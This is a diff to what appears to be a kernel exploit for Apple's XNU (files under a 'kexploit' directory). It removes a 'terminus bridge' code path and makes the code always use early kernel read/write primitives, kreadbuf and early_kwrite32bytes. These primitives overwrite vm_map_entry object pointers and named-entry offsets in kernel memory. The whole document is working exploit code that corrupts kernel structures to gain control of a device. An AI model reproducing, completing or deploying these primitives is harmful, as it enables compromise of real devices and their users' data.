@@ -15,7 +15,6 @@
 #import "../../kexploit/offsets.h"
 #import "../../kexploit/kutils.h"
 #import "../../kexploit/kexploit_opa334.h"
-#import "../../kexploit/terminus_bridge.h"
 
 #define VM_PAGE_PACKED_PTR_BITS                         31
 #define VM_PAGE_PACKED_PTR_SHIFT                        6
@@ -706,15 +705,13 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
     // outside vme_object_or_delta in that block is preserved byte for byte.
     {
         const uint64_t odOff = offsetof(struct vm_map_entry, vme_object_or_delta);
+        uint8_t blk[EARLY_KRW_LENGTH];
+        kreadbuf(nextAddr + VME_BLOCK_HI, blk, sizeof(blk));
+
         const uint32_t newOD = (uint32_t)packedPointer;
-        if (terminus_is_active()) {
-            kwrite32(nextAddr + odOff, newOD);
-        } else {
-            uint8_t blk[EARLY_KRW_LENGTH];
-            kreadbuf(nextAddr + VME_BLOCK_HI, blk, sizeof(blk));
-            memcpy(blk + (odOff - VME_BLOCK_HI), &newOD, sizeof(newOD));
-            early_kwrite32bytes(nextAddr + VME_BLOCK_HI, blk);
-        }
+        memcpy(blk + (odOff - VME_BLOCK_HI), &newOD, sizeof(newOD));
+
+        early_kwrite32bytes(nextAddr + VME_BLOCK_HI, blk);
 
         // Readback kept, log dropped. The read is not diagnostic: it is the
         // MISMATCH guard immediately below, which is what stands between a stale
@@ -814,15 +811,13 @@ static struct VMShmem vm_create_shmem_with_object_locked(struct VMObject *object
         (void)copySize;
 
         if (offAt != NE_NONE && offAt + sizeof(uint64_t) <= VNE_BLOCK_BYTES) {
+            uint8_t blk[EARLY_KRW_LENGTH];
+            kreadbuf(shmemNamedEntry, blk, sizeof(blk));
+
             const uint64_t newOffset = pageObjectOffset;
-            if (terminus_is_active()) {
-                kwrite64(shmemNamedEntry + offAt, newOffset);
-            } else {
-                uint8_t blk[EARLY_KRW_LENGTH];
-                kreadbuf(shmemNamedEntry, blk, sizeof(blk));
-                memcpy(blk + offAt, &newOffset, sizeof(newOffset));
-                early_kwrite32bytes(shmemNamedEntry, blk);
-            }
+            memcpy(blk + offAt, &newOffset, sizeof(newOffset));
+
+            early_kwrite32bytes(shmemNamedEntry, blk);
 
             // The readback that used to sit here is gone with the log, and that is
             // a deliberate removal rather than an oversight: it existed only to be
